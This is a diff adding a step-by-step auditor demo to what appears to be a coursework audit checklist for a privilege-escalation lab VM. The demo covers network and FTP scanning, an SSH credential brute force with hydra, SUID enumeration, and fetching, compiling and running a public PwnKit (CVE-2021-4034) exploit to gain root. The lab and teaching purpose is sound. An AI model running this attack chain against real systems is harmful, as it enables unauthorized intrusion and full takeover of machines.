@@ -46,3 +46,111 @@ $ sha1sum <filename>
 ##### Ask the student to explain clearly each exploit and how we can fix it!
 
 ###### DOES the student explain clearly what are the steps taken to fix each vulnerability?
+
+---
+
+## Live Reproduction — Commands for Auditor Demo
+
+Run in order. `<TARGET_IP>` is discovered fresh in step 3 — it may differ from the
+`10.106.3.28` used in `README.md` if the VM picks up a new DHCP lease on bridged mode.
+
+### 1. Repo content check
+
+```console
+ls -la README.md flag.png LICENSE
+```
+
+### 2. Explain Privilege Escalation
+
+No command — verbal explanation.
+
+Privilege escalation is the act of exploiting a bug, misconfiguration, or design flaw in an
+operating system or application to gain access rights beyond what an account is normally
+granted — moving from a limited/unprivileged user to a more powerful one. It splits into two
+types:
+
+- **Vertical** — a low-privilege user gains higher privileges (e.g. `ftp` → `root`). This is
+  what this VM demonstrates.
+- **Horizontal** — a user at the same privilege level accesses another user's resources without
+  authorization.
+
+In this challenge specifically: starting as the unprivileged `ftp` account reached over SSH,
+then abusing an unpatched SUID binary (`pkexec`, CVE-2021-4034/PwnKit) to execute code as root —
+going from "authenticated but limited" to "full control of the machine." Full detail in
+`README.md` → "What is Privilege Escalation?"
+
+### 3. Verify the VM image SHA1
+
+```console
+sha1sum ~/Downloads/01-Local1.utm.zip
+```
+
+Expected: `d4a40ca50044778ddc01a57ac16382e4140000e0`
+
+### 4. Find the target IP address
+
+Boot the VM in UTM with the network mode set to **Bridged**, then:
+
+```console
+ifconfig en8
+# note the host's own subnet, e.g. inet 10.106.3.38 netmask 0xffffff00 → 10.106.3.0/24
+
+nmap -sn 10.106.3.0/24
+```
+
+Match the responding host's MAC address against the VM's virtual NIC MAC (visible in
+UTM's VM settings, or in the host's QEMU process args) to confirm `<TARGET_IP>`.
+
+### 5. Become root
+
+```console
+# Port scan
+nmap -sV -p- <TARGET_IP>
+
+# FTP enumeration
+nmap --script ftp-anon -p 21 <TARGET_IP>
+curl ftp://<TARGET_IP>/
+curl -v -Q "SITE HELP" ftp://<TARGET_IP>/          # confirms mod_copy / CVE-2015-3306 NOT present
+
+# Web enumeration
+gobuster dir -u http://<TARGET_IP>/ -w /tmp/common.txt -x txt,php,html,bak,zip,tar,gz,sh,c,conf
+
+# SSH auth check
+ssh -o PreferredAuthentications=none <TARGET_IP>   # confirms password auth is enabled
+
+# Recreate the small targeted credential list used originally, then brute-force
+printf 'ftp\nroot\nadmin\n' > /tmp/users.txt
+printf 'ftp\nftp123\nadmin\npassword\n' > /tmp/passwords.txt
+hydra -L /tmp/users.txt -P /tmp/passwords.txt ssh://<TARGET_IP>
+# -> valid creds: ftp:ftp
+
+# Foothold
+ssh ftp@<TARGET_IP>
+# password: ftp
+
+# Local enumeration (run on the target, over the SSH session above)
+id
+uname -a
+sudo -l
+find / -perm -4000 -type f 2>/dev/null
+pkexec --version
+dpkg -l | grep -i policykit
+
+# Exploit CVE-2021-4034 (PwnKit)
+cd /tmp
+curl -o poc.c https://raw.githubusercontent.com/arthepsy/CVE-2021-4034/main/cve-2021-4034-poc.c
+gcc poc.c -o poc
+./poc
+id   # expect: uid=0(root) gid=0(root)
+```
+
+### 6. Show the flag
+
+```console
+cat /root/root.txt
+```
+
+### 7. Explain each exploit and its fix
+
+No command — verbal explanation, see `README.md` → "Vulnerabilities Found & How to Fix
+Each One" (anonymous FTP, weak/reused SSH credentials, unpatched `pkexec`).
